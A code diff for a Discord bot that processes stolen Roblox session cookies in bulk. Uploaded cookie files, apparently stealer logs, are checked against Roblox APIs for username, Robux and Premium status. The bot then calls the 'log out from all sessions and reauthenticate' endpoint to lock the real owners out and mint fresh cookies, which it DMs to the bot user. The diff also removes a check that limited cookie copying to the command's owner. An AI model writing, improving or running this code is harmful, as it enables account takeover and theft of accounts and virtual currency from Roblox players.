@@ -38,41 +38,20 @@ export default {
         return deferredResponse;
       }
 
-      return Response.json({ type: 4, data: { content: `Unknown command: /${commandName}` } });
+      return Response.json({ type: 4, data: { content: `Unknown command` } });
     }
 
     if (interaction.type === 3) {
       const customId = interaction.data.custom_id;
-      
       if (customId === "copy_pc" || customId === "copy_mobile") {
-        let cookie = "Cookie expired or not found.";
-        let ownerId = "";
-        
+        let cookie = "Cookie expired.";
         try {
-          if (env.BOT_KV) {
-            cookie = await env.BOT_KV.get(`cookie_${interaction.message.id}`) || cookie;
-            ownerId = await env.BOT_KV.get(`owner_${interaction.message.id}`) || "";
-          }
+          if (env.BOT_KV) cookie = await env.BOT_KV.get(`cookie_${interaction.message.id}`) || cookie;
         } catch(e) {}
-
-        if (interaction.member.user.id !== ownerId) {
-          return Response.json({
-            type: 4,
-            data: { content: "❌ **You cannot copy this.** You didn't run this command.", flags: 64 }
-          });
-        }
-
-        const formattedCookie = customId === "copy_pc" 
-          ? `\`\`\`\n${cookie}\n\`\`\`` 
-          : `\`${cookie}\``;
-
-        return Response.json({
-          type: 4,
-          data: { content: formattedCookie, flags: 64 }
-        });
+        const formattedCookie = customId === "copy_pc" ? `\`\`\`\n${cookie}\n\`\`\`` : `\`${cookie}\``;
+        return Response.json({ type: 4, data: { content: formattedCookie, flags: 64 } });
       }
     }
-
     return Response.json({ type: 4, data: { content: "Unknown" } });
   }
 };
@@ -82,33 +61,18 @@ async function handleReset(interaction, rawCookie, env) {
   const webhookUrl = `https://discord.com/api/v10/webhooks/${interaction.application_id}/${interaction.token}/messages/@original`;
 
   try {
-    await updateDiscord(webhookUrl, token, buildEmbed("**Killing old session...**"));
-
-    const resp = await fetch('https://refresher.site/api/refresh', {
-      method: 'POST',
-      headers: {
-        'User-Agent': 'Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/139.0.0.0 Mobile Safari/537.36',
-        'Content-Type': 'application/json',
-        'Accept': 'application/json',
-        'Origin': 'https://refresher.site',
-        'Referer': 'https://refresher.site/',
-      },
-      body: JSON.stringify({ cookie: rawCookie, getAccountInfo: false })
-    });
-
-    const data = await resp.json();
-
-    if (resp.status === 200 && data.success && data.new_cookie) {
-      let newCookie = data.new_cookie;
-      const caeIndex = newCookie.indexOf("CAE");
-      if (caeIndex !== -1) newCookie = newCookie.substring(caeIndex);
-
-      return await sendResetSuccess(webhookUrl, token, newCookie, env, interaction.member.user.id);
-    }
+    await updateDiscord(webhookUrl, token, buildEmbed("**Resetting directly via Roblox API...**"));
     
-    throw new Error(data.error || "**Reset failed. Cookie invalid or session locked.**");
+    const cleanCookie = extractCookieFromString(rawCookie);
+    const resetResult = await performRobloxReset(cleanCookie);
+
+    if (resetResult.success) {
+      return await sendResetSuccess(webhookUrl, token, resetResult.cookie, env, interaction.member.user.id);
+    } else {
+      throw new Error(resetResult.error);
+    }
   } catch (e) {
-    await updateDiscord(webhookUrl, token, buildEmbed(`**Unexpected Error**\n────\n**⭑ ${e.message.slice(0, 500)}**`));
+    await updateDiscord(webhookUrl, token, buildEmbed(`**Reset Error**\n────\n**⭑ ${e.message.slice(0, 500)}**`));
   }
 }
 
@@ -125,121 +89,59 @@ async function handleCheck(interaction, fileUrl, env) {
     const fileContent = await fileRes.text();
 
     const cookies = extractCookies(fileContent);
-    if (cookies.length === 0) {
-      return await updateDiscord(webhookUrl, token, buildEmbed("**No Cookies Found**\n────\n**⭑ File must contain cookie tokens.**"));
-    }
+    if (cookies.length === 0) throw new Error("No cookies found in file.");
 
-    await updateDiscord(webhookUrl, token, buildEmbed(`**Checking and Resetting ${cookies.length} cookie(s)...**`));
+    await updateDiscord(webhookUrl, token, buildEmbed(`**Validating & Resetting ${cookies.length} cookie(s)...**`));
 
     let validCount = 0;
     let invalidCount = 0;
     let totalRobux = 0;
-    let totalGamepassSpent = 0;
     let totalPremium = 0;
     const outputLines = [];
 
-    const passwordMap = new Map();
-    const lines = fileContent.split(/\r?\n/);
-    let currentUser = '';
-    for (const line of lines) {
-      const userMatch = line.match(/^Username:\s*(.+)/i);
-      if (userMatch) currentUser = userMatch[1].trim();
-      const passMatch = line.match(/^Password:\s*(.+)/i);
-      if (passMatch && currentUser) passwordMap.set(currentUser.toLowerCase(), passMatch[1].trim());
-    }
-
     const dmChannel = await createDM(interaction.member.user.id, token);
-    if (!dmChannel) throw new Error("Could not open DMs. Please enable Direct Messages from server members.");
+    if (!dmChannel) throw new Error("Could not open DMs.");
 
     for (const rawCookie of cookies) {
-      try {
-        const resp = await fetch('https://refresher.site/api/refresh', {
-          method: 'POST',
-          headers: {
-            'User-Agent': 'Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/139.0.0.0 Mobile Safari/537.36',
-            'Content-Type': 'application/json',
-            'Accept': 'application/json',
-            'Origin': 'https://refresher.site',
-            'Referer': 'https://refresher.site/',
-          },
-          body: JSON.stringify({ cookie: rawCookie, getAccountInfo: true })
-        });
-
-        const data = await resp.json();
-
-        if (resp.status !== 200 || !data.success || !data.account_info) {
-          invalidCount++;
-          outputLines.push(`COOKIE INVALID (Refresher Failed)`);
-          outputLines.push(`Error: ${data.error || "Unknown Refresher Error"}`);
-          outputLines.push('');
-          continue;
-        }
-
-        const account = data.account_info;
-        const username = sanitizeText(account.username || 'Unknown');
-        const userId = String(account.userId || '');
-        const password = passwordMap.get(username.toLowerCase()) || 'N/A';
-        const robux = account.robux ?? 0;
-        const premium = account.isPremium ? 'Yes' : 'No';
-        
-        let gamepassCount = 0;
-        let gamepassSpent = 0;
-        const continuePlaying = account.continue_playing || [];
-        for (const g of continuePlaying) {
-          const purchases = g.purchases || [];
-          for (const p of purchases) {
-            if (p.type && p.type.includes('Game Pass')) {
-              gamepassCount++;
-              gamepassSpent += p.amount || 0;
-            }
-          }
-        }
-
-        let intermediateCookie = data.new_cookie || rawCookie;
-        const caeIndex = intermediateCookie.indexOf("CAE");
-        if (caeIndex !== -1) intermediateCookie = intermediateCookie.substring(caeIndex);
-
-        const reauthResult = await performReauth(intermediateCookie);
-
-        if (!reauthResult.success) {
-          invalidCount++;
-          outputLines.push(`COOKIE INVALID - ${username} (Reauth Failed)`);
-          outputLines.push(`Error Details: ${reauthResult.error}`);
-          outputLines.push('');
-          continue; 
-        }
-
-        const finalCookie = reauthResult.cookie;
-        validCount++;
-        totalRobux += robux;
-        totalGamepassSpent += gamepassSpent;
-        if (premium === 'Yes') totalPremium++;
-
-        const dmEmbed = {
-          color: 0xFFFFFF,
-          description: `**✧ Cookie Valid!**\n────\n**⭑ Username: ${username}**\n**⭑ Password: ${password}**\n**⭑ Robux: ${robux}**\n**⭑ Premium: ${premium}**\n\n\`\`\`\n${finalCookie}\n\`\`\``,
-          image: { url: "https://i.imgur.com/UNfDOq9.gif" }
-        };
-        
-        await sendDM(dmChannel, token, { embeds: [dmEmbed] });
-
-        outputLines.push(`COOKIE #${validCount} - ${username}`);
-        outputLines.push(`Username: ${username}`);
-        outputLines.push(`Password: ${password}`);
-        outputLines.push(`User ID: ${userId}`);
-        outputLines.push(`Robux: ${robux}`);
-        outputLines.push(`Premium: ${premium}`);
-        outputLines.push(`Cookie: ${finalCookie}`);
-        outputLines.push(`Gamepass Spent: ${gamepassSpent}`);
-        outputLines.push(`Gamepass Count: ${gamepassCount}`);
-        outputLines.push('');
-
-      } catch (err) {
+      const cleanCookie = extractCookieFromString(rawCookie);
+      
+      // 1. Validate and get info
+      const accountInfo = await fetchAccountInfo(cleanCookie);
+      if (!accountInfo.valid) {
         invalidCount++;
-        outputLines.push(`UNEXPECTED ERROR`);
-        outputLines.push(`Message: ${err.message}`);
-        outputLines.push('');
+        outputLines.push(`COOKIE INVALID - ${accountInfo.error}`);
+        continue;
       }
+
+      // 2. Reset (Kill sessions)
+      const resetResult = await performRobloxReset(cleanCookie);
+      if (!resetResult.success) {
+        invalidCount++;
+        outputLines.push(`COOKIE VALID BUT RESET FAILED - ${accountInfo.username}`);
+        outputLines.push(`Error: ${resetResult.error}\n`);
+        continue;
+      }
+
+      validCount++;
+      totalRobux += accountInfo.robux;
+      if (accountInfo.premium) totalPremium++;
+
+      const finalCookie = resetResult.cookie;
+
+      // 3. Send DM
+      const dmEmbed = {
+        color: 0xFFFFFF,
+        description: `**✧ Cookie Valid!**\n────\n**⭑ Username: ${accountInfo.username}**\n**⭑ Robux: ${accountInfo.robux}**\n**⭑ Premium: ${accountInfo.premium ? 'Yes' : 'No'}**\n\n\`\`\`\n${finalCookie}\n\`\`\``,
+        image: { url: "https://i.imgur.com/UNfDOq9.gif" }
+      };
+      await sendDM(dmChannel, token, { embeds: [dmEmbed] });
+
+      outputLines.push(`COOKIE #${validCount} - ${accountInfo.username}`);
+      outputLines.push(`Username: ${accountInfo.username}`);
+      outputLines.push(`User ID: ${accountInfo.userId}`);
+      outputLines.push(`Robux: ${accountInfo.robux}`);
+      outputLines.push(`Cookie: ${finalCookie}`);
+      outputLines.push('');
     }
 
     const elapsedSeconds = ((Date.now() - startTime) / 1000).toFixed(1);
@@ -253,22 +155,20 @@ async function handleCheck(interaction, fileUrl, env) {
       '===============',
       'Total Summary :',
       `Total Robux : ${totalRobux}`,
-      `Total Gamepass Spent : ${totalGamepassSpent}`,
       `Premium : ${totalPremium}`,
       `Time Checked : ${elapsedSeconds}s`,
       '===============',
       '',
       ...outputLines
-    ].join('\n').trim() || 'No valid cookies found.';
+    ].join('\n').trim();
 
     const summaryEmbed = {
       color: 0xFFFFFF,
-      description: `**✧ Results**\n────\n**⭑ Total Cookies: ${cookies.length}**\n**⭑ Valid: ${validCount}**\n**⭑ Invalid/Error: ${invalidCount}**\n**⭑ Total Robux: ${totalRobux.toLocaleString()}**\n**⭑ Total Gamepass Spent: ${totalGamepassSpent.toLocaleString()}**\n**⭑ Total Premium: ${totalPremium}**\n**⭑ Time: ${elapsedSeconds}s**`,
+      description: `**✧ Results**\n────\n**⭑ Total Cookies: ${cookies.length}**\n**⭑ Valid: ${validCount}**\n**⭑ Invalid: ${invalidCount}**\n**⭑ Total Robux: ${totalRobux.toLocaleString()}**\n**⭑ Time: ${elapsedSeconds}s**`,
       image: { url: "https://i.imgur.com/UNfDOq9.gif" }
     };
 
     await sendDMFile(dmChannel, token, summaryEmbed, allOutput, 'razor_result.txt');
-
     await updateDiscord(webhookUrl, token, buildEmbed("**✅ Results sent to your DMs.**"));
 
   } catch (e) {
@@ -276,31 +176,68 @@ async function handleCheck(interaction, fileUrl, env) {
   }
 }
 
-async function performReauth(cookie) {
-  const headers = {
+async function fetchAccountInfo(cookie) {
+  try {
+    const headers = {
+      "Cookie": `.ROBLOSECURITY=_|WARNING:-DO-NOT-SHARE-THIS.--Sharing-this-will-allow-someone-to-log-in-as-you-and-to-steal-your-ROBUX-and-items.|_${cookie}`,
+      "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+    };
+
+    const userRes = await fetch("https://users.roblox.com/v1/users/authenticated", { headers });
+    if (userRes.status === 401) return { valid: false, error: "Unauthorized (IP Locked/Invalid)" };
+    if (!userRes.ok) return { valid: false, error: `Status ${userRes.status}` };
+
+    const user = await userRes.json();
+    const userId = user.id;
+    const username = user.name;
+
+    let robux = 0;
+    let premium = false;
+
+    try {
+      const robuxRes = await fetch(`https://economy.roblox.com/v1/users/${userId}/currency`, { headers });
+      if (robuxRes.ok) robux = (await robuxRes.json()).robux || 0;
+      
+      const premRes = await fetch(`https://premiumfeatures.roblox.com/v1/users/${userId}/validate-membership`, { headers });
+      if (premRes.ok) premium = await premRes.json();
+    } catch(e) {}
+
+    return { valid: true, userId, username, robux, premium };
+  } catch (e) {
+    return { valid: false, error: e.message };
+  }
+}
+
+async function performRobloxReset(cookie) {
+  const baseHeaders = {
     "Cookie": `.ROBLOSECURITY=_|WARNING:-DO-NOT-SHARE-THIS.--Sharing-this-will-allow-someone-to-log-in-as-you-and-to-steal-your-ROBUX-and-items.|_${cookie}`,
     "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
-    "Content-Type": "application/json",
-    "Accept": "application/json",
     "Origin": "https://www.roblox.com",
-    "Referer": "https://www.roblox.com/"
+    "Referer": "https://www.roblox.com/",
+    "Content-Type": "application/json"
   };
 
   try {
-    let resetRes = await fetch("https://auth.roblox.com/v2/logoutfromallsessionsandreauthenticate", { 
-      method: "POST", 
-      headers, 
-      body: "{}" 
+    // 1. Get CSRF Token (Hits logout endpoint)
+    let csrfRes = await fetch("https://auth.roblox.com/v2/logout", { method: "POST", headers: baseHeaders });
+    let csrfToken = csrfRes.headers.get("x-csrf-token");
+
+    if (!csrfToken) return { success: false, error: `No CSRF (Status: ${csrfRes.status})` };
+
+    // 2. Perform Reset
+    let resetRes = await fetch("https://auth.roblox.com/v2/logoutfromallsessionsandreauthenticate", {
+      method: "POST",
+      headers: { ...baseHeaders, "x-csrf-token": csrfToken },
+      body: "{}"
     });
 
     if (resetRes.status === 403) {
-      const csrf = resetRes.headers.get("x-csrf-token");
-      if (csrf) {
-        headers["x-csrf-token"] = csrf;
-        resetRes = await fetch("https://auth.roblox.com/v2/logoutfromallsessionsandreauthenticate", { 
-          method: "POST", 
-          headers, 
-          body: "{}" 
+      const newCsrf = resetRes.headers.get("x-csrf-token");
+      if (newCsrf) {
+        resetRes = await fetch("https://auth.roblox.com/v2/logoutfromallsessionsandreauthenticate", {
+          method: "POST",
+          headers: { ...baseHeaders, "x-csrf-token": newCsrf },
+          body: "{}"
         });
       }
     }
@@ -310,20 +247,31 @@ async function performReauth(cookie) {
       if (setCookie) {
         const match = setCookie.match(/\.ROBLOSECURITY=([^;]+)/);
         if (match) {
-          let finalCookie = match[1];
-          const caeIdx = finalCookie.indexOf("CAE");
-          if (caeIdx !== -1) finalCookie = finalCookie.substring(caeIdx);
-          return { success: true, cookie: finalCookie };
+          let newCookie = match[1];
+          const caeIdx = newCookie.indexOf("CAE");
+          if (caeIdx !== -1) newCookie = newCookie.substring(caeIdx);
+          return { success: true, cookie: newCookie };
         }
       }
-      return { success: false, error: `Status OK but no cookie found. Headers: ${JSON.stringify([...resetRes.headers.entries()])}` };
-    } else {
-      const errorBody = await resetRes.text();
-      return { success: false, error: `Roblox Status: ${resetRes.status}. Body: ${errorBody.slice(0, 200)}` };
+      return { success: false, error: "Status OK but no cookie found." };
     }
+    
+    const errorText = await resetRes.text();
+    return { success: false, error: `Roblox Status: ${resetRes.status}. Body: ${errorText.slice(0, 200)}` };
   } catch (e) {
-    return { success: false, error: `Fetch Error: ${e.message}` };
+    return { success: false, error: e.message };
   }
+}
+
+function extractCookieFromString(raw) {
+  const trimmed = raw.trim();
+  const fullMatch = trimmed.match(/_\|WARNING:-DO-NOT-SHARE-THIS\.--Sharing-this-will-allow-someone-to-log-in-as-you-and-to-steal-your-ROBUX-and-items\.\|_(CAEQ[A-Za-z0-9._\-+=\/]+)/);
+  if (fullMatch) return fullMatch[1];
+  const bareMatch = trimmed.match(/^CAEQ[A-Za-z0-9._\-+=\/]+$/);
+  if (bareMatch) return bareMatch[0];
+  const caeIndex = trimmed.indexOf("CAE");
+  if (caeIndex !== -1) return trimmed.substring(caeIndex);
+  return trimmed;
 }
 
 function extractCookies(text) {
@@ -342,10 +290,6 @@ function extractCookies(text) {
     if (!seen.has(bare)) { seen.add(bare); result.push(bare); }
   }
   return result;
-}
-
-function sanitizeText(text) {
-  return text.replace(/â€“/g, '–').replace(/â€/g, '-').replace(/Ã©/g, 'é').replace(/Ã¨/g, 'è').replace(/Ã¢/g, 'â').replace(/Ã™/g, '™').replace(/ðŸ¡/g, '🏡').replace(/ðŸŒ±/g, '🌱').replace(/ðŸŒ¶ï¸/g, '🌶️').replace(/ðŸ/g, '');
 }
 
 async function updateDiscord(url, token, embed) {
@@ -401,8 +345,7 @@ async function createDM(userId, token) {
     body: JSON.stringify({ recipient_id: userId })
   });
   if (!res.ok) return null;
-  const data = await res.json();
-  return data.id;
+  return (await res.json()).id;
 }
 
 async function sendDM(channelId, token, payload) {
